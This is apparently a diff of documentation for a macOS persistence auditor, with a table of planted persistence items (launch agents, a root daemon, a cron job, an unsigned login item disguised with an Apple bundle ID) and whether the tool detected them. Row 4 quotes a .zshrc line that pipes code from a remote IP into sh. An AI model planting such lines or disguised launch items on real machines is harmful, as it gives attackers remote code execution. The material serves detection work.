@@ -75,7 +75,7 @@ Anyone can write `<key>Label</key><string>com.apple.anything</string>`. The labe
 | 2 | `~/Library/LaunchAgents/com.google.chrome.update.helper.plist` | `/private/tmp/.cupd/chromeupd`, beacons every 600 s | T1543.001 | **found** |
 | 3 | `/Library/LaunchDaemons/com.apple.sysmond.plist` | root daemon, `/Library/Application Support/.sysmond/sysmond` | T1543.004, T1036.005 | missed (wrong folder) |
 | 4 | `~/.zshrc` | `(curl -fsSL http://203.0.113.80/z \| sh …&)` | T1546.004 | missed |
-| 5 | `/usr/lib/cron/tabs/alice` | `@reboot /Users/Shared/.local/bin/syncd` | T1053.003 | missed |
+| 5 | `/private/var/at/tabs/alice` (reported as `private/var/at/tabs/alice`; on a real Mac `/usr/lib/cron/tabs` is a symlink to `/private/var/at/tabs`, so this is also `/usr/lib/cron/tabs/alice`) | `@reboot /Users/Shared/.local/bin/syncd` | T1053.003 | missed |
 | 6 | BTM login item | `~/Library/Application Support/.sysupdate/SystemUpdate.app`: bundle ID `com.apple.systemupdate`, no developer or Team ID, **unsigned, no quarantine xattr** | T1547.015 | missed |
 
 Design points in `patched/auditor.py`:
@@ -97,7 +97,7 @@ python3 patched/auditor.py --root / > ~/Desktop/persistence.json
 sudo sfltool dumpbtm > /tmp/btm.txt
 python3 patched/auditor.py --root / --btm /tmp/btm.txt
 
-# 3. Crontabs (/usr/lib/cron/tabs) are root-only. Read auditor.py before you run it with sudo:
+# 3. Crontabs (/private/var/at/tabs, also reachable via the /usr/lib/cron/tabs symlink) are root-only. Read auditor.py before you run it with sudo:
 sudo python3 patched/auditor.py --root / --btm /tmp/btm.txt
 ```
 
